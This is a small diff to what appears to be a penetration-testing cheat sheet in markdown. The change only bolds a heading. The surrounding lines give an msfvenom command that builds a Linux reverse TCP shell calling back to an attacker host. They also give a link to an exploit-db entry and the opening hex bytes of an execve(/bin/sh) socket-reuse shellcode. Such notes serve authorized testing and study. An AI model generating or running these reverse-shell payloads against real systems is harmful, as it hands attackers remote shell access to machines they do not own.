@@ -34,7 +34,7 @@ For Linux
 * Linux: `msfvenom -p linux/x86/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
 * -f python,c...
 
-Linux/x86 - execve(/bin/sh) + Socket Re-Use Shellcode (50 bytes)
+**Linux/x86 - execve(/bin/sh) + Socket Re-Use Shellcode (50 bytes)**
 * https://www.exploit-db.com/exploits/34060
 * "\x6a\x02\x5b\x6a\x29\x58\xcd\x80\x48\x89\xc6"
 * "\x31\xc9\x56\x5b\x6a\x3f\x58\xcd\x80\x41\x80"
